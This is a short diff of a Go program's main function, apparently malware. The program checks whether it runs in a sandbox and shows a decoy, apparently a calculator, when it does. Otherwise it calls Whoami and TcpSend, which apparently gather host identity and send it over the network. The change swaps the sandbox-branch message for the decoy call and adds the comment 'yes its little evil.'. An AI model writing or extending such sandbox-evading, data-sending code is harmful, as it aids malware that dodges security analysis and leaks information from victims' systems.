@@ -9,7 +9,9 @@ import (
 
 func main() {
 	if AntiSandbox.Checksandbox() {
-		fmt.Println("nice try.")
+		// yes its little evil .
+		fmt.Println("oh...")
+		AntiSandbox.Calulator()
 	} else {
 		Whoami.Whoami()
 		tcp.TcpSend()
